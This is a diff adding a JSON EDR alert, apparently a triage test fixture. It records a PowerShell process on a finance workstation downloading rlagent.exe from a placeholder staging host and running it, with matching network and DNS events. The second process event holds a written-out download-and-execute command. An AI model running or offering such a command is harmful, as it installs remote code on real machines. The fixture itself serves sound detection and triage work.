@@ -1,0 +1,55 @@
+{
+ "alert_id": "HOLD5-10",
+ "title": "PowerShell fetched an executable and started it",
+ "source": "EDR",
+ "host": "WS-FIN-58",
+ "description": "PowerShell downloaded a file to Temp and ran it.",
+ "process_events": [
+  {
+   "timestamp": "2026-12-11T14:31:00Z",
+   "pid": 3300,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\gfarrell"
+  },
+  {
+   "timestamp": "2026-12-11T14:31:22Z",
+   "pid": 6710,
+   "ppid": 3300,
+   "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "command_line": "powershell.exe -NoP -c \"iwr http://stage.redline-pt.example/p/rlagent.exe -OutFile $env:TEMP\\rlagent.exe; & $env:TEMP\\rlagent.exe\"",
+   "user": "CORP\\gfarrell"
+  },
+  {
+   "timestamp": "2026-12-11T14:31:27Z",
+   "pid": 6744,
+   "ppid": 6710,
+   "image": "C:\\Users\\gfarrell\\AppData\\Local\\Temp\\rlagent.exe",
+   "command_line": "C:\\Users\\gfarrell\\AppData\\Local\\Temp\\rlagent.exe",
+   "user": "CORP\\gfarrell"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-12-11T14:31:24Z",
+   "pid": 6710,
+   "src_ip": "10.31.7.58",
+   "dst_ip": "198.51.100.178",
+   "dst_port": 80,
+   "protocol": "tcp",
+   "bytes_out": 410,
+   "bytes_in": 284000,
+   "domain": "stage.redline-pt.example"
+  }
+ ],
+ "dns_queries": [
+  {
+   "timestamp": "2026-12-11T14:31:23Z",
+   "query": "stage.redline-pt.example",
+   "response_ips": [
+    "198.51.100.178"
+   ]
+  }
+ ]
+}
